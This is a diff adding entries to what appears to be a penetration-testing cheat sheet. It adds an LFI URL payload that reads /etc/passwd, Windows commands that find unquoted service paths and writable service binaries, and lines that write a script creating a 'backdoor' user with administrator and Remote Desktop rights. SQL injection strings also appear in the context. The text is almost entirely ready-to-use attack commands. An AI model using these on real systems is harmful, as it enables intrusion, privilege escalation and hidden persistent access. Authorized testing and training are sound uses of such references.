@@ -94,6 +94,11 @@
 `' or 1=1 --`    
 `' or 1=1 -- -`    
 
+### * LFI Example    
+***
+
+`http://target/index.php?id=../../../../../etc/passwd%00`    
+
 ### * File Transfers    
 
 ***
@@ -312,6 +317,41 @@ if you see a list of databases, you are system administrator!
 
 ##### In Windows Environment
 `systeminfo`
+
+**Finding unquoted paths**    
+`wmic service get name,displayname,pathname,startmode |findstr /i "Auto" |findstr /i /v "C:\Windows\\" |findstr /i /v """`       
+
+
+**Finding permissions for files**    
+Look out for ( F ), ( C ), ( M )    
+
+For XP and older    
+`cacls "C:\folder\file.exe"`    
+
+Process    
+`sc query state= all | findstr "SERVICE_NAME:" >> Servicenames.txt`    
+
+`FOR /F %i in (Servicenames.txt) DO echo %i`     
+`type Servicenames.txt`    
+
+`FOR /F "tokens=2 delims= " %i in (Servicenames.txt) DO @echo %i >> services.txt`    
+
+`FOR /F %i in (services.txt) DO @sc qc %i | findstr "BINARY_PATH_NAME" >> path.txt`    
+
+For Vista and above    
+`icacls "C:\folder\file.exe"`    
+
+
+
+**Adding user and adding user to administrator and remore desktop group in file**    
+`echo net user backdoor backdoor /add >> test.cmd`    
+`echo net localgroup administrators backdoor /add >> test.cmd`    
+`echo net localgroup "Remote Desktop users" backdoor /add >> test.cmd`    
+
+
+Process    
+`for /f "tokens=2 delims='='" %a in ('wmic service list full^|find /i "pathname"^|find /i /v "system32"') do @echo %a >> c:\windows\temp\permissions.txt`    
+`for /f eol^=^"^ delims^=^" %a in (c:\windows\temp\permissions.txt) do cmd.exe /c icacls "%a"`    
 
 ##### In Linux Environment    
 
